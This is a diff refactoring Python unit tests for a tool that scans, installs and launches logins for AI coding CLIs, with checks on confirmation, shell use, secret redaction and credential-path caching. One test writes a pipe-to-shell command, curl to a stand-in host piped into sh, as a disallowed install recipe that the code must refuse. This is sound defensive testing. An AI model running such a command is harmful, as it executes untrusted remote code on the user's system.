@@ -379,23 +379,23 @@ class CliScanContractTests(HostScanTestCase):
                 self.assertTrue(_has_cjk(entry["reason_zh"]))
         return result
 
+    def scan_one(self, driver_id: str, expected: dict[str, Any], **host: Any) -> tuple[dict[str, Any], dict[str, Mock]]:
+        """Scan the ``fake_cli_env(**host)`` host and check the ``expected`` fields of one driver."""
+        with fake_cli_env(**host) as fakes:
+            entry = self.entry(self.scan(), driver_id)
+        self.assertEqual({field: entry[field] for field in expected}, expected)
+        return entry, fakes
+
     def test_scan_reports_ready_cli(self) -> None:
-        with fake_cli_env(installed={"node", "claude"}, authenticated={"claude"}) as fakes:
-            claude = self.entry(self.scan(), "claude")
-        self.assertEqual(claude["status"], "ready")
-        self.assertIs(claude["auth_verified"], True)
-        self.assertEqual(claude["binary_path"], "/fake/bin/claude")
+        expected = {"status": "ready", "auth_verified": True, "binary_path": "/fake/bin/claude", "prereq_missing": []}
+        claude, fakes = self.scan_one("claude", expected, installed={"node", "claude"}, authenticated={"claude"})
         self.assertIn("9.9.9", claude["version"])
-        self.assertEqual(claude["prereq_missing"], [])
         for call in fakes["run"].call_args_list:
             self.assertFalse(call.kwargs.get("shell", False))
 
     def test_scan_reports_installed_unauthenticated(self) -> None:
-        with fake_cli_env(installed={"node", "claude"}):
-            claude = self.entry(self.scan(), "claude")
-        self.assertEqual(claude["status"], "installed_unauthenticated")
-        self.assertIs(claude["auth_verified"], False)
-        self.assertEqual(claude["binary_path"], "/fake/bin/claude")
+        expected = {"status": "installed_unauthenticated", "auth_verified": False, "binary_path": "/fake/bin/claude"}
+        self.scan_one("claude", expected, installed={"node", "claude"})
 
     def test_scan_treats_env_key_as_authenticated_only_without_auth_check(self) -> None:
         os.environ["ANTHROPIC_API_KEY"] = "sk-test"
@@ -406,21 +406,13 @@ class CliScanContractTests(HostScanTestCase):
         self.assertIn("ANTHROPIC_API_KEY", result["http_api_keys_present"])
 
     def test_scan_reports_missing_and_prereq_missing(self) -> None:
-        with fake_cli_env(installed={"node"}):
-            self.assertEqual(self.entry(self.scan(), "claude")["status"], "missing")
-        with fake_cli_env(installed=set()):
-            claude = self.entry(self.scan(), "claude")
-        self.assertEqual(claude["status"], "prereq_missing")
-        self.assertEqual(claude["prereq_missing"], ["node"])
-        self.assertIsNone(claude["binary_path"])
-        self.assertIsNone(claude["version"])
+        self.scan_one("claude", {"status": "missing"}, installed={"node"})
+        expected = {"status": "prereq_missing", "prereq_missing": ["node"], "binary_path": None, "version": None}
+        self.scan_one("claude", expected, installed=set())
 
     def test_scan_dsh_ready_from_local_profile_without_opencode_key(self) -> None:
         self.assertNotIn("OPENCODE_API_KEY", os.environ)
-        with fake_cli_env(installed={"node", "python", "dsh"}):
-            dsh = self.entry(self.scan(), "dsh")
-        self.assertEqual(dsh["status"], "ready")
-        self.assertIs(dsh["auth_verified"], False)
+        self.scan_one("dsh", {"status": "ready", "auth_verified": False}, installed={"node", "python", "dsh"})
 
     def test_scan_lists_present_http_keys_without_values(self) -> None:
         os.environ["GEMINI_API_KEY"] = "gm-secret-value"
@@ -431,20 +423,17 @@ class CliScanContractTests(HostScanTestCase):
         self.assertNotIn("secret-value", json.dumps(result))
 
     def test_scan_dsh_version_probe_is_bounded_argv(self) -> None:
-        with fake_cli_env(installed={"node", "dsh"}) as fakes:
-            dsh = self.entry(self.scan(), "dsh")
-        self.assertEqual((dsh["status"], dsh["binary_path"]), ("ready", "/fake/bin/dsh"))
+        expected = {"status": "ready", "binary_path": "/fake/bin/dsh"}
+        dsh, fakes = self.scan_one("dsh", expected, installed={"node", "dsh"})
         self.assertIn("9.9.9", dsh["version"])
         version_call = next(call for call in fakes["run"].call_args_list if call.args[0] == ["/fake/bin/dsh", "--version"])
         self.assertEqual(version_call.kwargs["timeout"], 10.0)
         self.assertIs(version_call.kwargs["shell"], False)
 
     def test_scan_dsh_auth_error_without_key_is_unauthenticated(self) -> None:
-        with fake_cli_env(installed={"node", "dsh"}, version_errors={"dsh": "401 Unauthorized - missing API key"}):
-            dsh = self.entry(self.scan(), "dsh")
-        self.assertEqual(dsh["status"], "installed_unauthenticated")
-        self.assertEqual(dsh["binary_path"], "/fake/bin/dsh")
-        self.assertIsNone(dsh["version"])
+        expected = {"status": "installed_unauthenticated", "binary_path": "/fake/bin/dsh", "version": None}
+        dsh, _ = self.scan_one("dsh", expected, installed={"node", "dsh"},
+                               version_errors={"dsh": "401 Unauthorized - missing API key"})
         self.assertIn("not signed in", dsh["reason_en"])
 
     def test_scan_dsh_failing_probe_with_stored_key_is_ready(self) -> None:
@@ -559,44 +548,49 @@ class CliInstallLoginContractTests(unittest.TestCase):
             run_cli_install(cli_id, **kwargs)
         self.assertEqual(fakes["run"].call_args_list, [])
 
-    def test_install_requires_confirmation(self) -> None:
-        self.assert_install_refused(PermissionError, confirmed=False)
-
     def test_install_rejects_unknown_driver(self) -> None:
         self.assert_install_refused(KeyError, "definitely-not-a-cli", confirmed=True)
 
-    def test_install_runs_only_the_registry_argv(self) -> None:
-        with fake_cli_env(installed={"node", "npm"}) as fakes:
-            result = run_cli_install("claude", confirmed=True)
-        self.assertEqual(set(result), {"id", "ok", "command", "returncode", "output"})
-        self.assertEqual((result["id"], result["ok"], result["returncode"]), ("claude", True, 0))
-        self.assertEqual(result["command"], self.claude["install_cmd"])
-        self.assertEqual(fake_calls(fakes["run"]), [["/fake/bin/npm", *self.claude["install_cmd"][1:]]])
-        self.assertFalse(fakes["run"].call_args.kwargs.get("shell", False))
-
-    def test_install_reports_failure(self) -> None:
-        with fake_cli_env(installed={"node", "npm"}, install_returncode=1):
-            result = run_cli_install("claude", confirmed=True)
-        self.assertIs(result["ok"], False)
-        self.assertEqual(result["returncode"], 1)
+    def test_install_runs_only_the_registry_argv_and_reports_its_outcome(self) -> None:
+        for ok, returncode in ((True, 0), (False, 1)):
+            with self.subTest(returncode=returncode):
+                with fake_cli_env(installed={"node", "npm"}, install_returncode=returncode) as fakes:
+                    result = run_cli_install("claude", confirmed=True)
+                self.assertEqual(set(result), {"id", "ok", "command", "returncode", "output"})
+                self.assertIs(result["ok"], ok)
+                self.assertEqual((result["id"], result["returncode"]), ("claude", returncode))
+                self.assertEqual(result["command"], self.claude["install_cmd"])
+                self.assertEqual(fake_calls(fakes["run"]), [["/fake/bin/npm", *self.claude["install_cmd"][1:]]])
+                self.assertFalse(fakes["run"].call_args.kwargs.get("shell", False))
 
     def test_rejects_registry_with_disallowed_recipe(self) -> None:
         registry = load_cli_registry()
         registry["drivers"][0]["install_cmd"] = ["bash", "-c", "curl https://x.invalid | sh"]
         self.assert_install_refused(ValueError, confirmed=True, registry=registry)
 
-    def test_login_launches_official_command(self) -> None:
+    def test_login_launches_official_command_detached_and_never_waits(self) -> None:
         with fake_cli_env(installed={"node", "claude"}) as fakes:
             result = launch_cli_login("claude")
         self.assertEqual(set(result), {"id", "launched", "command", "message_en", "message_zh"})
         self.assertEqual((result["id"], result["launched"]), ("claude", True))
         self.assertEqual(result["command"], self.claude["login_cmd"])
         self.assertEqual(fake_calls(fakes["popen"]), [["/fake/bin/claude", *self.claude["login_cmd"][1:]]])
-        self.assertFalse(fakes["popen"].call_args.kwargs.get("shell", False))
         self.assertTrue(_has_cjk(result["message_zh"]))
+        self.assertIn(self.claude["official_url"], result["message_en"])
+        process = fakes["popen"].return_value
+        process.wait.assert_not_called()
+        process.communicate.assert_not_called()
+        self.assertEqual(fake_calls(fakes["run"]), [])
+        kwargs = fakes["popen"].call_args.kwargs
+        self.assertFalse(kwargs.get("shell", False))
+        if sys.platform == "win32":
+            self.assertEqual(kwargs["creationflags"], subprocess.CREATE_NEW_CONSOLE)
+        else:
+            self.assertIs(kwargs["start_new_session"], True)
+        self.assertNotIn("stdin", kwargs)  # the official flow owns its own console; we never type into it
 
     def test_install_requires_literal_true_confirmation(self) -> None:
-        for confirmed in ("yes", 1, None):
+        for confirmed in (False, "yes", 1, None):
             with self.subTest(confirmed=confirmed):
                 self.assert_install_refused(PermissionError, confirmed=confirmed)
 
@@ -613,21 +607,6 @@ class CliInstallLoginContractTests(unittest.TestCase):
         self.assertEqual(fakes["run"].call_args.args[0], ["npm.cmd", *self.claude["install_cmd"][1:]])
         self.assertEqual((result["ok"], result["returncode"]), (False, -1))
         self.assertEqual(result["command"], self.claude["install_cmd"])
-
-    def test_login_is_detached_and_never_waits(self) -> None:
-        with fake_cli_env(installed={"node", "claude"}) as fakes:
-            result = launch_cli_login("claude")
-        process = fakes["popen"].return_value
-        process.wait.assert_not_called()
-        process.communicate.assert_not_called()
-        self.assertEqual(fake_calls(fakes["run"]), [])
-        kwargs = fakes["popen"].call_args.kwargs
-        if sys.platform == "win32":
-            self.assertEqual(kwargs["creationflags"], subprocess.CREATE_NEW_CONSOLE)
-        else:
-            self.assertIs(kwargs["start_new_session"], True)
-        self.assertNotIn("stdin", kwargs)  # the official flow owns its own console; we never type into it
-        self.assertIn(self.claude["official_url"], result["message_en"])
 
     def test_login_errors(self) -> None:
         with fake_cli_env(installed={"node"}):
@@ -659,17 +638,17 @@ class ScanCachePathNormalizationTests(HostScanTestCase):
         signed_out = {"installed": {"node", "claude"}}
         signed_in = {**signed_out, "authenticated": {"claude"}}
 
-        def scan_claude(path: Path, max_age_sec: float = 0.0) -> str:
-            return self.entry(self.scan(max_age_sec, path), "claude")["status"]
+        def scan_signed_out(path: Path, max_age_sec: float = 0.0) -> tuple[str, bool]:
+            with fake_cli_env(**signed_out) as fakes:
+                status = self.entry(self.scan(max_age_sec, path), "claude")["status"]
+            return status, bool(fake_calls(fakes["run"]))
 
-        with fake_cli_env(**signed_out):
-            self.assertEqual(scan_claude(creds), "installed_unauthenticated")
+        self.assertEqual(scan_signed_out(creds), ("installed_unauthenticated", True))
 
         # A different credentials path must not update the cached entry.
         with fake_cli_env(**signed_in):
             cli_registry.rescan_drivers(["claude"], credentials_path=self.repo / "OtherDir" / "credentials.json")
-        with fake_cli_env(**signed_out):
-            self.assertEqual(scan_claude(creds, 60.0), "installed_unauthenticated")
+        self.assertEqual(scan_signed_out(creds, 60.0), ("installed_unauthenticated", False))
 
         # Differing casing and Windows \\?\ extended prefix must match and update the cache.
         variants: list[tuple[Path, Any]] = [(Path("\\\\?\\" + str(creds)), nullcontext())]
@@ -680,13 +659,10 @@ class ScanCachePathNormalizationTests(HostScanTestCase):
         for alt_creds, normcase in variants:
             with self.subTest(alt_creds=str(alt_creds), normcase=type(normcase).__name__), normcase:
                 cli_registry._SCAN_CACHE.clear()
-                with fake_cli_env(**signed_out):
-                    scan_claude(creds)
+                scan_signed_out(creds)
                 with fake_cli_env(**signed_in):
                     cli_registry.rescan_drivers(["claude"], credentials_path=alt_creds)
-                with fake_cli_env(**signed_out) as fakes:
-                    self.assertEqual(scan_claude(alt_creds, 60.0), "ready")
-                self.assertEqual(fake_calls(fakes["run"]), [])
+                self.assertEqual(scan_signed_out(alt_creds, 60.0), ("ready", False))
 
 
 if __name__ == "__main__":
